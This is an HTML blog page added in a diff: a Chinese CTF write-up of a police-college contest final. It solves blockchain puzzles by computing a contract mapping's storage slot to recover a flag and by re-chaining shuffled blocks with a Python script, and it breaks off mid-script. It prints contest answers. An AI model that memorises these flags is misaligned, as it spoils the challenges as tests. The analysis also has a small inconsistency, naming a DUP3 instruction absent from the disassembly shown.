@@ -1,0 +1,739 @@
+<!DOCTYPE html><html lang="zh-CN" data-theme="light"><head><meta charset="UTF-8"><meta http-equiv="X-UA-Compatible" content="IE=edge"><meta name="viewport" content="width=device-width, initial-scale=1.0,viewport-fit=cover"><title>上海公安学院第四届学生实战应用能力大赛网络攻防竞赛决赛 WriteUp | 琉璃幻彩的博客</title><meta name="author" content="琉璃幻彩"><meta name="copyright" content="琉璃幻彩"><meta name="format-detection" content="telephone=no"><meta name="theme-color" content="#ffffff"><meta name="description" content="SPC 第四届学生实战应用能力大赛网络攻防竞赛决赛 WriteUp赛事信息区块链金库的深度题目信息决赛赞助商在私有链上部署了一个结算金库合约。审计报告写着：「敏感凭据没有访问控制，但埋得很深。」附件 167a907516bf446ebb9c588a77546226.zip，内含三样东西：  Vault.sol：合约源码 deployed_runtime.hex：部署后的 runtime 字节码 s">
+<meta property="og:type" content="article">
+<meta property="og:title" content="上海公安学院第四届学生实战应用能力大赛网络攻防竞赛决赛 WriteUp">
+<meta property="og:url" content="https://fightergodnemo.github.io/2026/12/10/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E4%B8%8A%E6%B5%B7%E5%85%AC%E5%AE%89%E5%AD%A6%E9%99%A2%E7%AC%AC%E5%9B%9B%E5%B1%8A%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2%E7%AB%9E%E8%B5%9B%E5%86%B3%E8%B5%9B/index.html">
+<meta property="og:site_name" content="琉璃幻彩的博客">
+<meta property="og:description" content="SPC 第四届学生实战应用能力大赛网络攻防竞赛决赛 WriteUp赛事信息区块链金库的深度题目信息决赛赞助商在私有链上部署了一个结算金库合约。审计报告写着：「敏感凭据没有访问控制，但埋得很深。」附件 167a907516bf446ebb9c588a77546226.zip，内含三样东西：  Vault.sol：合约源码 deployed_runtime.hex：部署后的 runtime 字节码 s">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://fightergodnemo.github.io/img/avatar.jpg">
+<meta property="article:published_time" content="2026-12-13T07:42:25.592Z">
+<meta property="article:modified_time" content="2026-12-10T15:52:00.000Z">
+<meta property="article:author" content="琉璃幻彩">
+<meta property="article:tag" content="CTF">
+<meta property="article:tag" content="SPC攻防决赛">
+<meta property="article:tag" content="上海公安学院">
+<meta name="twitter:card" content="summary">
+<meta name="twitter:image" content="https://fightergodnemo.github.io/img/avatar.jpg"><script type="application/ld+json">{
+  "@context": "https://schema.org",
+  "@type": "BlogPosting",
+  "headline": "上海公安学院第四届学生实战应用能力大赛网络攻防竞赛决赛 WriteUp",
+  "url": "https://fightergodnemo.github.io/2026/12/10/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E4%B8%8A%E6%B5%B7%E5%85%AC%E5%AE%89%E5%AD%A6%E9%99%A2%E7%AC%AC%E5%9B%9B%E5%B1%8A%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2%E7%AB%9E%E8%B5%9B%E5%86%B3%E8%B5%9B/",
+  "image": "https://fightergodnemo.github.io/img/avatar.jpg",
+  "datePublished": "2026-12-13T07:42:25.592Z",
+  "dateModified": "2026-12-10T15:52:00.000Z",
+  "author": [
+    {
+      "@type": "Person",
+      "name": "琉璃幻彩",
+      "url": "https://FighterGodNemo.github.io"
+    }
+  ]
+}</script><link rel="shortcut icon" href="/img/favicon.jpg"><link rel="canonical" href="https://fightergodnemo.github.io/2026/12/10/Capture_The_Flag_%E5%A4%BA%E6%97%97%E8%B5%9B/%E4%B8%8A%E6%B5%B7%E5%85%AC%E5%AE%89%E5%AD%A6%E9%99%A2%E7%AC%AC%E5%9B%9B%E5%B1%8A%E7%BD%91%E7%BB%9C%E6%94%BB%E9%98%B2%E7%AB%9E%E8%B5%9B%E5%86%B3%E8%B5%9B/index.html"><link rel="preconnect" href="https://cdn.staticfile.org"/><link rel="stylesheet" href="/css/index.css?v=5.5.4"><link rel="stylesheet" href="https://cdn.staticfile.org/font-awesome/6.5.2/css/all.min.css"><script>
+    (() => {
+      
+    const saveToLocal = {
+      set: (key, value, ttl) => {
+        if (!ttl) return
+        const expiry = Date.now() + ttl * 86400000
+        localStorage.setItem(key, JSON.stringify({ value, expiry }))
+      },
+      get: key => {
+        const itemStr = localStorage.getItem(key)
+        if (!itemStr) return undefined
+        const { value, expiry } = JSON.parse(itemStr)
+        if (Date.now() > expiry) {
+          localStorage.removeItem(key)
+          return undefined
+        }
+        return value
+      }
+    }
+
+    window.btf = {
+      saveToLocal,
+      getScript: (url, attr = {}) => new Promise((resolve, reject) => {
+        const script = document.createElement('script')
+        script.src = url
+        script.async = true
+        Object.entries(attr).forEach(([key, val]) => script.setAttribute(key, val))
+        script.onload = script.onreadystatechange = () => {
+          if (!script.readyState || /loaded|complete/.test(script.readyState)) resolve()
+        }
+        script.onerror = reject
+        document.head.appendChild(script)
+      }),
+      getCSS: (url, id) => new Promise((resolve, reject) => {
+        const link = document.createElement('link')
+        link.rel = 'stylesheet'
+        link.href = url
+        if (id) link.id = id
+        link.onload = link.onreadystatechange = () => {
+          if (!link.readyState || /loaded|complete/.test(link.readyState)) resolve()
+        }
+        link.onerror = reject
+        document.head.appendChild(link)
+      }),
+      addGlobalFn: (key, fn, name = false, parent = window) => {
+        if (!true && key.startsWith('pjax')) return
+        const globalFn = parent.globalFn || {}
+        globalFn[key] = globalFn[key] || {}
+        globalFn[key][name || Object.keys(globalFn[key]).length] = fn
+        parent.globalFn = globalFn
+      }
+    }
+  
+      
+      
+      const asideStatus = saveToLocal.get('aside-status')
+      if (asideStatus !== undefined) {
+        document.documentElement.classList.toggle('hide-aside', asideStatus === 'hide')
+      }
+    
+      
+    const detectApple = () => {
+      if (/iPad|iPhone|iPod|Macintosh/.test(navigator.userAgent)) {
+        document.documentElement.classList.add('apple')
+      }
+    }
+    detectApple()
+  
+    })()
+  </script><script>const GLOBAL_CONFIG = {
+  root: '/',
+  algolia: undefined,
+  localSearch: {"path":"/search.20261213074243389.json","preload":false,"top_n_per_article":1,"unescape":false,"pagination":{"enable":false,"hitsPerPage":8},"languages":{"hits_empty":"未找到符合您查询的内容：${query}","hits_stats":"共找到 ${hits} 篇文章"}},
+  translate: undefined,
+  highlight: {"plugin":"highlight.js","highlightCopy":true,"highlightLang":true,"highlightHeightLimit":false,"highlightFullpage":false,"highlightMacStyle":false},
+  copy: {
+    success: '复制成功',
+    error: '复制失败',
+    noSupport: '浏览器不支持'
+  },
+  relativeDate: {
+    homepage: false,
+    post: false
+  },
+  runtime: '',
+  dateSuffix: {
+    just: '刚刚',
+    min: '分钟前',
+    hour: '小时前',
+    day: '天前',
+    month: '个月前'
+  },
+  copyright: {"limitCount":150,"languages":{"author":"作者: 琉璃幻彩","link":"链接: ","source":"来源: 琉璃幻彩的博客","info":"著作权归作者所有。商业转载请联系作者获得授权，非商业转载请注明出处。"}},
+  lightbox: 'medium_zoom',
+  Snackbar: undefined,
+  infinitegrid: {
+    js: 'https://cdn.staticfile.org/egjs-infinitegrid/4.13.0/infinitegrid.min.js',
+    buttonText: '加载更多'
+  },
+  isPhotoFigcaption: false,
+  islazyloadPlugin: false,
+  isAnchor: true,
+  percent: {
+    toc: true,
+    rightside: false,
+  },
+  autoDarkmode: false
+}</script><script id="config-diff">var GLOBAL_CONFIG_SITE = {
+  title: '上海公安学院第四届学生实战应用能力大赛网络攻防竞赛决赛 WriteUp',
+  isHighlightShrink: false,
+  isToc: true,
+  pageType: 'post'
+}</script><script src="/js/bg-firstpaint.js?v=20260402-2"></script><link rel="stylesheet" href="/css/custom.css?v=20261027-1"><link rel="stylesheet" href="/css/read-polish.css?v=20261030-1"><link rel="alternate" type="application/atom+xml" href="/atom.xml" title="琉璃幻彩的博客"><meta name="generator" content="Hexo 8.1.1"><meta name="keywords" content="CTF,上海公安学院,SPC攻防决赛"></head><body><div class="bg-animation" id="web_bg"></div><div id="sidebar"><div id="menu-mask"></div><div id="sidebar-menus"><div class="avatar-img text-center"><img src="/img/avatar.jpg" onerror="this.onerror=null;this.src='/img/friend_404.gif'" alt="avatar"/ loading='lazy'></div><div class="site-data text-center"><a href="/archives/"><div class="headline">文章</div><div class="length-num">280</div></a><a href="/tags/"><div class="headline">标签</div><div class="length-num">228</div></a><a href="/categories/"><div class="headline">分类</div><div class="length-num">40</div></a></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 主页</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/link/"><i class="fa-fw fas fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" href="/messageboard/"><i class="fa-fw fas fa-comment-dots"></i><span> 留言板</span></a></div><div class="menus_item"><a class="site-page" href="/contest-radar/"><i class="fa-fw fas fa-bullseye"></i><span> 竞赛情报</span></a></div><div class="menus_item"><a class="site-page" href="/report/"><i class="fa-fw fas fa-chart-column"></i><span> 数据报告</span></a></div><div class="menus_item"><a class="site-page" href="/portfolio/"><i class="fa-fw fas fa-layer-group"></i><span> 作品集</span></a></div></div></div></div><div class="post" id="body-wrap"><header class="post-bg" id="page-header" data-has-custom-post-top-img="0"><nav id="nav"><span id="blog-info"><a class="nav-site-title" href="/"><span class="site-name">琉璃幻彩的博客</span></a><a class="nav-page-title" href="/"><span class="site-name">上海公安学院第四届学生实战应用能力大赛网络攻防竞赛决赛 WriteUp</span><span class="site-name"><i class="fa-solid fa-circle-arrow-left"></i><span>  返回首页</span></span></a></span><div id="menus"><div id="search-button"><span class="site-page social-icon search"><i class="fas fa-search fa-fw"></i><span> 搜索</span></span></div><div class="menus_items"><div class="menus_item"><a class="site-page" href="/"><i class="fa-fw fas fa-home"></i><span> 主页</span></a></div><div class="menus_item"><a class="site-page" href="/categories/"><i class="fa-fw fas fa-folder-open"></i><span> 分类</span></a></div><div class="menus_item"><a class="site-page" href="/tags/"><i class="fa-fw fas fa-tags"></i><span> 标签</span></a></div><div class="menus_item"><a class="site-page" href="/archives/"><i class="fa-fw fas fa-archive"></i><span> 归档</span></a></div><div class="menus_item"><a class="site-page" href="/link/"><i class="fa-fw fas fa-link"></i><span> 友链</span></a></div><div class="menus_item"><a class="site-page" href="/messageboard/"><i class="fa-fw fas fa-comment-dots"></i><span> 留言板</span></a></div><div class="menus_item"><a class="site-page" href="/contest-radar/"><i class="fa-fw fas fa-bullseye"></i><span> 竞赛情报</span></a></div><div class="menus_item"><a class="site-page" href="/report/"><i class="fa-fw fas fa-chart-column"></i><span> 数据报告</span></a></div><div class="menus_item"><a class="site-page" href="/portfolio/"><i class="fa-fw fas fa-layer-group"></i><span> 作品集</span></a></div></div><div id="toggle-menu"><span class="site-page"><i class="fas fa-bars fa-fw"></i></span></div></div></nav><div id="post-info"><h1 class="post-title">上海公安学院第四届学生实战应用能力大赛网络攻防竞赛决赛 WriteUp</h1><div id="post-meta"><div class="meta-firstline"><span class="post-meta-date"><i class="far fa-calendar-alt fa-fw post-meta-icon"></i><span class="post-meta-label">发表于</span><time class="post-meta-date-created" datetime="2026-12-13T07:42:25.592Z" title="发表于 2026-12-13 07:42:25">2026-12-13</time><span class="post-meta-separator">|</span><i class="fas fa-history fa-fw post-meta-icon"></i><span class="post-meta-label">更新于</span><time class="post-meta-date-updated" datetime="2026-12-10T15:52:00.000Z" title="更新于 2026-12-10 15:52:00">2026-12-10</time></span><span class="post-meta-categories"><span class="post-meta-separator">|</span><i class="fas fa-inbox fa-fw post-meta-icon"></i><a class="post-meta-categories" href="/categories/Capture-The-Flag-%E5%A4%BA%E6%97%97%E8%B5%9B/">Capture_The_Flag_夺旗赛</a></span></div><div class="meta-secondline"><span class="post-meta-separator">|</span><span class="post-meta-wordcount"><i class="far fa-file-word fa-fw post-meta-icon"></i><span class="post-meta-label">总字数:</span><span class="word-count">10.2k</span><span class="post-meta-separator">|</span><i class="far fa-clock fa-fw post-meta-icon"></i><span class="post-meta-label">阅读时长:</span><span>43分钟</span></span></div></div></div><div id="scroll-down"><i class="fas fa-angle-down scroll-down-effects"></i></div></header><main class="layout" id="content-inner"><div id="post"><article class="container post-content" id="article-container"><div id="post-outdate-notice" data="{&quot;limitDay&quot;:365,&quot;messagePrev&quot;:&quot;本文最后更新于&quot;,&quot;messageNext&quot;:&quot;天前，内容可能已过时，请以最新官方资料为准。&quot;,&quot;postUpdate&quot;:&quot;2026-12-10 15:52:00&quot;}" hidden></div><h1 id="SPC-第四届学生实战应用能力大赛网络攻防竞赛决赛-WriteUp"><a href="#SPC-第四届学生实战应用能力大赛网络攻防竞赛决赛-WriteUp" class="headerlink" title="SPC 第四届学生实战应用能力大赛网络攻防竞赛决赛 WriteUp"></a>SPC 第四届学生实战应用能力大赛网络攻防竞赛决赛 WriteUp</h1><h2 id="赛事信息"><a href="#赛事信息" class="headerlink" title="赛事信息"></a>赛事信息</h2><h2 id="区块链"><a href="#区块链" class="headerlink" title="区块链"></a>区块链</h2><h3 id="金库的深度"><a href="#金库的深度" class="headerlink" title="金库的深度"></a>金库的深度</h3><h4 id="题目信息"><a href="#题目信息" class="headerlink" title="题目信息"></a>题目信息</h4><p>决赛赞助商在私有链上部署了一个结算金库合约。审计报告写着：「敏感凭据没有访问控制，但埋得很深。」附件 <code>167a907516bf446ebb9c588a77546226.zip</code>，内含三样东西：</p>
+<ul>
+<li><code>Vault.sol</code>：合约源码</li>
+<li><code>deployed_runtime.hex</code>：部署后的 runtime 字节码</li>
+<li><code>storage_dump.json</code>：一次链上存储快照</li>
+</ul>
+<p>要求挖出金库最深处的凭据。</p>
+<h4 id="存储布局"><a href="#存储布局" class="headerlink" title="存储布局"></a>存储布局</h4><p>先读源码。<code>Vault.sol</code> 的变量声明顺序直接决定槽位：</p>
+<table>
+<thead>
+<tr>
+<th>槽</th>
+<th>变量</th>
+<th>类型</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>slot 0</td>
+<td><code>unlocked</code></td>
+<td><code>uint256</code></td>
+</tr>
+<tr>
+<td>slot 1</td>
+<td><code>owner</code></td>
+<td><code>address</code></td>
+</tr>
+<tr>
+<td>slot 2</td>
+<td><code>_gap</code></td>
+<td><code>uint256[1]</code></td>
+</tr>
+<tr>
+<td>slot 3</td>
+<td><code>vault</code></td>
+<td><code>mapping(bytes32 =&gt; bytes32)</code></td>
+</tr>
+</tbody></table>
+<p><code>mapping</code> 不占实际槽位，它的每个条目位置是算出来的：<code>keccak256(key ‖ slot)</code>。所以「埋得很深」指的必然是 slot 3 里的某个映射条目。</p>
+<h4 id="反汇编-runtime"><a href="#反汇编-runtime" class="headerlink" title="反汇编 runtime"></a>反汇编 runtime</h4><p><code>deployed_runtime.hex</code> 只有 65 字节，短得可疑——它不可能是完整可执行代码。反汇编出来是一段意图明确的片段：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">PUSH32 0x000000000000000000000062656e656174685468655375726661636532303236</span><br><span class="line">PUSH1  0x03</span><br><span class="line">SHA3</span><br><span class="line">SLOAD</span><br><span class="line">RETURN(0x20)</span><br></pre></td></tr></table></figure>
+
+<p>那段 <code>PUSH32</code> 的尾部是可读 ASCII：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">62 65 6e 65 61 74 68 54 68 65 53 75 72 66 61 63 65 32 30 32 36</span><br><span class="line">b  e  n  e  a  t  h  T  h  e  S  u  r  f  a  c  e  2  0  2  6</span><br></pre></td></tr></table></figure>
+
+<p>也就是注释里说的「部署口令」<code>beneathTheSurface2026</code>。紧接着 <code>PUSH1 0x03</code> 把这个 32 字节 key 和槽号 3 一起喂给 <code>SHA3</code>，再 <code>SLOAD</code> 取值、返回 32 字节。</p>
+<p>这段字节码在语义上正好是 Solidity 计算映射槽位的那套逻辑：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">slot = keccak256(bytes32(key) ‖ uint256(3))</span><br></pre></td></tr></table></figure>
+
+<p>顺带说一句，这段字节码本身跑不起来（<code>SHA3</code> 之前没有 <code>MSTORE</code>、<code>DUP3</code> 会栈下溢），它的作用就是泄露口令和算法，不要真去部署它。</p>
+<h4 id="计算槽号"><a href="#计算槽号" class="headerlink" title="计算槽号"></a>计算槽号</h4><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> Crypto.Hash <span class="keyword">import</span> keccak</span><br><span class="line"></span><br><span class="line">key32 = <span class="string">b&quot;beneathTheSurface2026&quot;</span>.rjust(<span class="number">32</span>, <span class="string">b&quot;\x00&quot;</span>)</span><br><span class="line">h = keccak.new(digest_bits=<span class="number">256</span>)</span><br><span class="line">h.update(key32 + (<span class="number">3</span>).to_bytes(<span class="number">32</span>, <span class="string">&quot;big&quot;</span>))</span><br><span class="line"><span class="built_in">print</span>(<span class="string">&quot;0x&quot;</span> + h.hexdigest())</span><br></pre></td></tr></table></figure>
+
+<p>结果：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">0x91eb5084bcbf33c3a5aa317e13d276b77fb5adc3a378eb42149c4661e07f8198</span><br></pre></td></tr></table></figure>
+
+<p>拿这个值去 <code>storage_dump.json</code> 里查，逐字节命中，而且它是整份快照里<strong>唯一一个落在 <code>0x00–0x2f</code> 范围之外</strong>的槽号——前 48 个槽是精心布置的诱饵区，真正的条目藏在哈希槽里。</p>
+<h4 id="取出凭据"><a href="#取出凭据" class="headerlink" title="取出凭据"></a>取出凭据</h4><p>该槽的值：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">0x666c61677b535430523447335f534c30545f4d34535433525f323032367d0000</span><br></pre></td></tr></table></figure>
+
+<p>按字节拆：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">66 6c 61 67 7b 53 54 30 52 34 47 33 5f 53 4c 30 54 5f 4d 34 53 54 33 52 5f 32 30 32 36 7d 00 00</span><br><span class="line">f  l  a  g  &#123;  S  T  0  R  4  G  3  _  S  L  0  T  _  M  4  S  T  3  R  _  2  0  2  6  &#125;  ␀  ␀</span><br></pre></td></tr></table></figure>
+
+<p>末尾两个 <code>0x00</code> 是 <code>bytes32</code> 的右填充，不属于 flag。</p>
+<h4 id="Flag"><a href="#Flag" class="headerlink" title="Flag"></a>Flag</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;ST0R4G3_SL0T_M4ST3R_2026&#125;</span><br></pre></td></tr></table></figure>
+
+
+<h4 id="坑"><a href="#坑" class="headerlink" title="坑"></a>坑</h4><ul>
+<li>快照 <code>0x00–0x2f</code> 全是诱饵：slot <code>0x07</code> 是 <code>nice_try_keep_digging</code>，slot <code>0x09</code> 是 <code>slot3_is_not_enough</code>。前者钓「直接扫槽」，后者钓「只算 slot 3 本身」——<code>mapping</code> 的条目不在 slot 3。</li>
+<li>槽值尾部的 <code>0x0000</code> 是填充，flag 到 <code>}</code> 为止。</li>
+<li>runtime 是残缺片段，别浪费时间试图执行或补全它。</li>
+<li>提交锁会被别的 agent 占用。当时的做法是读 <code>locks/submit.lock/owner.txt</code> 看谁占着，轮询到释放再 <code>mkdir</code> 原子抢。本次实际等了约 30 秒。</li>
+</ul>
+<h3 id="区块连连看"><a href="#区块连连看" class="headerlink" title="区块连连看"></a>区块连连看</h3><h4 id="题目信息-1"><a href="#题目信息-1" class="headerlink" title="题目信息"></a>题目信息</h4><p>运维从一台宕机的区块链节点里抢救出一份账本导出文件 <code>blocks.json</code>。冷启动时索引损坏，12 个区块顺序完全打乱。要求按「每个区块记着前一块的哈希指纹」把链重新串回去，读出账本里藏的消息。</p>
+<p>附件 <code>d1737752fdd54479a8bc9c4b0d118d67.zip</code>（1288 字节），解包得 <code>blocks.json</code>（3209 字节）。</p>
+<h4 id="数据观察"><a href="#数据观察" class="headerlink" title="数据观察"></a>数据观察</h4><p>顶层结构：</p>
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line">  <span class="attr">&quot;notice&quot;</span><span class="punctuation">:</span> <span class="string">&quot;某节点冷启动时导出的账本分片，顺序已乱。区块指纹为 sha256(index|prev_hash|nonce|data)。&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;blocks&quot;</span><span class="punctuation">:</span> <span class="punctuation">[</span></span><br><span class="line">    <span class="punctuation">&#123;</span><span class="attr">&quot;hash&quot;</span><span class="punctuation">:</span> <span class="string">&quot;...&quot;</span><span class="punctuation">,</span> <span class="attr">&quot;prev_hash&quot;</span><span class="punctuation">:</span> <span class="string">&quot;...&quot;</span><span class="punctuation">,</span> <span class="attr">&quot;nonce&quot;</span><span class="punctuation">:</span> <span class="string">&quot;...&quot;</span><span class="punctuation">,</span> <span class="attr">&quot;data&quot;</span><span class="punctuation">:</span> <span class="string">&quot;...&quot;</span><span class="punctuation">&#125;</span></span><br><span class="line">  <span class="punctuation">]</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
+
+<p><code>notice</code> 把指纹算法直接给了：<code>sha256(index|prev_hash|nonce|data)</code>。这行是整个题的关键——它同时提供了「怎么串链」和「怎么验证」。</p>
+<h4 id="三步还原"><a href="#三步还原" class="headerlink" title="三步还原"></a>三步还原</h4><ol>
+<li><strong>找创世块</strong>：<code>prev_hash</code> 为 64 个 <code>0</code> 的那块就是链头。文件里唯一命中 <code>473976b3…</code>。</li>
+<li><strong>串链</strong>：下一块满足 <code>hash == 当前块.prev_hash</code>，循环下去得到唯一的一条 12 块单链。</li>
+<li><strong>校验</strong>：按 <code>sha256(f&quot;{index}|{prev_hash}|{nonce}|{data}&quot;)</code>（UTF-8，index 从 0 起）重算每块 hash，与存档值比对。12&#x2F;12 全部一致，说明这份账本没有被篡改，链序可信。</li>
+</ol>
+<p>链序（hash 前 8 位）：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">473976b3 → d3014d62 → 40d92747 → 32eb22ea → cbec4da3 → 30e8b343</span><br><span class="line">→ 65b599d6 → 8725f015 → 4f9b4123 → 72d4c054 → 23bfd639 → ced3fbd2</span><br></pre></td></tr></table></figure>
+
+<p>按链序拼接每块的 <code>data</code>，末块的 <code>data</code> 直接就是 flag。</p>
+<h4 id="完整脚本"><a href="#完整脚本" class="headerlink" title="完整脚本"></a>完整脚本</h4><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">#!/usr/bin/env python3</span></span><br><span class="line"><span class="string">&quot;&quot;&quot;区块连连看: chain blocks by prev_hash, verify sha256(index|prev_hash|nonce|data), read message.&quot;&quot;&quot;</span></span><br><span class="line"><span class="keyword">import</span> hashlib</span><br><span class="line"><span class="keyword">import</span> json</span><br><span class="line"><span class="keyword">import</span> sys</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">main</span>(<span class="params">path</span>):</span><br><span class="line">    <span class="keyword">with</span> <span class="built_in">open</span>(path, <span class="string">&quot;r&quot;</span>, encoding=<span class="string">&quot;utf-8&quot;</span>) <span class="keyword">as</span> f:</span><br><span class="line">        doc = json.load(f)</span><br><span class="line">    blocks = doc[<span class="string">&quot;blocks&quot;</span>]</span><br><span class="line">    by_prev = &#123;&#125;</span><br><span class="line">    hashes = &#123;&#125;</span><br><span class="line">    <span class="keyword">for</span> b <span class="keyword">in</span> blocks:</span><br><span class="line">        hashes[b[<span class="string">&quot;hash&quot;</span>]] = b</span><br><span class="line">        by_prev.setdefault(b[<span class="string">&quot;prev_hash&quot;</span>], []).append(b)</span><br><span class="line"></span><br><span class="line">    zero = <span class="string">&quot;0&quot;</span> * <span class="number">64</span></span><br><span class="line">    starts = by_prev.get(zero, [])</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">f&quot;total blocks: <span class="subst">&#123;<span class="built_in">len</span>(blocks)&#125;</span>&quot;</span>)</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">f&quot;genesis candidates (prev_hash=0): <span class="subst">&#123;<span class="built_in">len</span>(starts)&#125;</span>&quot;</span>)</span><br><span class="line">    <span class="keyword">if</span> <span class="keyword">not</span> starts:</span><br><span class="line">        <span class="built_in">print</span>(<span class="string">&quot;NO GENESIS FOUND&quot;</span>)</span><br><span class="line">        <span class="keyword">return</span></span><br><span class="line">    cur = starts[<span class="number">0</span>]</span><br><span class="line">    order = []</span><br><span class="line">    seen = <span class="built_in">set</span>()</span><br><span class="line">    <span class="keyword">while</span> cur <span class="keyword">and</span> cur[<span class="string">&quot;hash&quot;</span>] <span class="keyword">not</span> <span class="keyword">in</span> seen:</span><br><span class="line">        order.append(cur)</span><br><span class="line">        seen.add(cur[<span class="string">&quot;hash&quot;</span>])</span><br><span class="line">        nxt = by_prev.get(cur[<span class="string">&quot;hash&quot;</span>], [])</span><br><span class="line">        nxt = [b <span class="keyword">for</span> b <span class="keyword">in</span> nxt <span class="keyword">if</span> b[<span class="string">&quot;hash&quot;</span>] <span class="keyword">not</span> <span class="keyword">in</span> seen]</span><br><span class="line">        cur = nxt[<span class="number">0</span>] <span class="keyword">if</span> nxt <span class="keyword">else</span> <span class="literal">None</span></span><br><span class="line"></span><br><span class="line">    <span class="built_in">print</span>(<span class="string">f&quot;chain length: <span class="subst">&#123;<span class="built_in">len</span>(order)&#125;</span>&quot;</span>)</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;=== ordered data ===&quot;</span>)</span><br><span class="line">    msg = <span class="string">&quot;&quot;</span></span><br><span class="line">    <span class="keyword">for</span> i, b <span class="keyword">in</span> <span class="built_in">enumerate</span>(order):</span><br><span class="line">        msg += b[<span class="string">&quot;data&quot;</span>]</span><br><span class="line">        <span class="built_in">print</span>(<span class="string">f&quot;[<span class="subst">&#123;i:02d&#125;</span>] <span class="subst">&#123;b[<span class="string">&#x27;data&#x27;</span>]&#125;</span>&quot;</span>)</span><br><span class="line"></span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;\n=== integrity check: sha256(index|prev_hash|nonce|data) ===&quot;</span>)</span><br><span class="line">    ok_all = <span class="literal">True</span></span><br><span class="line">    <span class="keyword">for</span> i, b <span class="keyword">in</span> <span class="built_in">enumerate</span>(order):</span><br><span class="line">        payloads = [</span><br><span class="line">            <span class="string">f&quot;<span class="subst">&#123;i&#125;</span>|<span class="subst">&#123;b[<span class="string">&#x27;prev_hash&#x27;</span>]&#125;</span>|<span class="subst">&#123;b[<span class="string">&#x27;nonce&#x27;</span>]&#125;</span>|<span class="subst">&#123;b[<span class="string">&#x27;data&#x27;</span>]&#125;</span>&quot;</span>,</span><br><span class="line">            <span class="string">f&quot;<span class="subst">&#123;i&#125;</span>|<span class="subst">&#123;b[<span class="string">&#x27;prev_hash&#x27;</span>]&#125;</span>|<span class="subst">&#123;b[<span class="string">&#x27;nonce&#x27;</span>]&#125;</span>|<span class="subst">&#123;b[<span class="string">&#x27;data&#x27;</span>]&#125;</span>\n&quot;</span>,</span><br><span class="line">        ]</span><br><span class="line">        <span class="keyword">match</span> = <span class="literal">None</span></span><br><span class="line">        <span class="keyword">for</span> p <span class="keyword">in</span> payloads:</span><br><span class="line">            h = hashlib.sha256(p.encode(<span 